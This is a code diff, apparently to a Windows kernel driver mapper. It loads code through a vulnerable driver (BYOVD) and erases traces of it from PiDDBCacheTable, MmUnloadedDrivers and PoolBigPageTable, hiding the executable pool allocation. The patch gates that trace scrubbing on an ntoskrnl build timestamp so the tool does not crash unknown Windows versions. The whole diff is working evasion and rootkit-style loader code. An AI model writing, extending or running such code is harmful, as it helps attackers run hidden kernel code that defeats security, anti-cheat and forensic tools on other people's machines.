@@ -49,6 +49,7 @@ struct pefile {
     uint32_t lfanew() const { return *(uint32_t*)(data + 0x3C); }
     uint8_t* opt() const { return data + lfanew() + 0x18; }
     uint32_t size_of_image() const { return *(uint32_t*)(opt() + 0x38); }
+    uint32_t timestamp() const { return *(uint32_t*)(data + lfanew() + 8); }
     uint16_t num_sections() const { return *(uint16_t*)(data + lfanew() + 6); }
     uint8_t* sections() const { return opt() + *(uint16_t*)(data + lfanew() + 0x14); }
 
@@ -1001,6 +1002,10 @@ static const uint64_t RVA_UNLOADED_PTR = 0xC2A440ULL;
 static const uint64_t RVA_KSDT         = 0xE018C0ULL;
 static const uint64_t RVA_POOLBIG_TABLE = 0xC16B70ULL;
 static const uint64_t RVA_POOLBIG_SIZE  = 0xC16B88ULL;
+// only touch the pi/ddb + unloaded + poolbig globals on the exact nt build they
+// came from. on any other nt version those RVAs point at different globals and
+// calling ExAcquireResourceExclusiveLite on the wrong one bugchecks (0x18).
+static const uint32_t TESTED_NT_TS = 0x1C62BEE3u;
 
 static bool start_byovd(pm::physmem& pm) {
     if (pm.open()) {
@@ -1362,7 +1367,10 @@ int wmain(int argc, wchar_t** argv) {
         GetSystemDirectoryW(sysdir, MAX_PATH);
         std::wstring ntpath = std::wstring(sysdir) + L"\\ntoskrnl.exe";
         if (!ntpe.load(to_str(ntpath).c_str())) { ERR("cannot load disk ntoskrnl.exe"); break; }
-        LOG("nt disk image: SizeOfImage=0x%x, %u sections", ntpe.size_of_image(), ntpe.num_sections());
+        const bool tested_nt = ntpe.timestamp() == TESTED_NT_TS;
+        LOG("nt disk image: SizeOfImage=0x%x, %u sections, TimeDateStamp=0x%08X", ntpe.size_of_image(), ntpe.num_sections(), ntpe.timestamp());
+        if (!tested_nt)
+            WARN("this nt build is not the 19041.6456 one the trace RVAs were taken from - piddbcache/unloaded/poolbig scrub will be skipped");
 
         uint32_t scno = sysno("NtLoadDriver");
         if (!scno) { ERR("cannot read NtLoadDriver syscall number from ntdll"); break; }
@@ -1430,15 +1438,15 @@ int wmain(int argc, wchar_t** argv) {
         lp.nt_base = ntb;
         lp.hal_base = 0;
         lp.entry_rva = pd.entry_rva;
-        lp.piddb_lock_va = ntb + RVA_PIDDB_LOCK;
-        lp.piddb_table_va = ntb + RVA_PIDDB_TABLE;
-        lp.unloaded_va = ntb + RVA_UNLOADED_PTR;
+        lp.piddb_lock_va = tested_nt ? ntb + RVA_PIDDB_LOCK : 0;
+        lp.piddb_table_va = tested_nt ? ntb + RVA_PIDDB_TABLE : 0;
+        lp.unloaded_va = tested_nt ? ntb + RVA_UNLOADED_PTR : 0;
         lp.nt_image_size = ntpe.size_of_image();
         lp.dpc_blob_va = (uint64_t)kDpcBlob;
         lp.dpc_blob_size = kDpcBlob_size;
         lp.dpc_entry_off = kDpcEntryOff;
-        lp.poolbig_table_va = ntb + RVA_POOLBIG_TABLE;
-        lp.poolbig_size_va = ntb + RVA_POOLBIG_SIZE;
+        lp.poolbig_table_va = tested_nt ? ntb + RVA_POOLBIG_TABLE : 0;
+        lp.poolbig_size_va = tested_nt ? ntb + RVA_POOLBIG_SIZE : 0;
         LOG("params: image=0x%llx size=0x%x entry=0x%x dpc_blob=0x%x(+0x%x) poolbig_table=0x%llx",
             (unsigned long long)lp.user_image, lp.image_size, pd.entry_rva,
             kDpcBlob_size, kDpcEntryOff, (unsigned long long)lp.poolbig_table_va);
@@ -1529,6 +1537,7 @@ int wmain(int argc, wchar_t** argv) {
             else WARN("mapped image header NOT verified zero (marker=0x%llx)", (unsigned long long)lp.verify_marker);
             if (lp.bigpool_status == 1) OK("PoolBigPageTable entry cleared (executable pool allocation hidden)");
             else if (lp.bigpool_status == 2) WARN("PoolBigPageTable entry found but size/tag validation failed - not cleared");
+            else if (lp.bigpool_status == 0x10 && !tested_nt) LOG("PoolBigPageTable cleanup skipped (unknown nt build)");
             else WARN("PoolBigPageTable entry not found/not cleared (status=%llu)", (unsigned long long)lp.bigpool_status);
         }
         success = mapped;
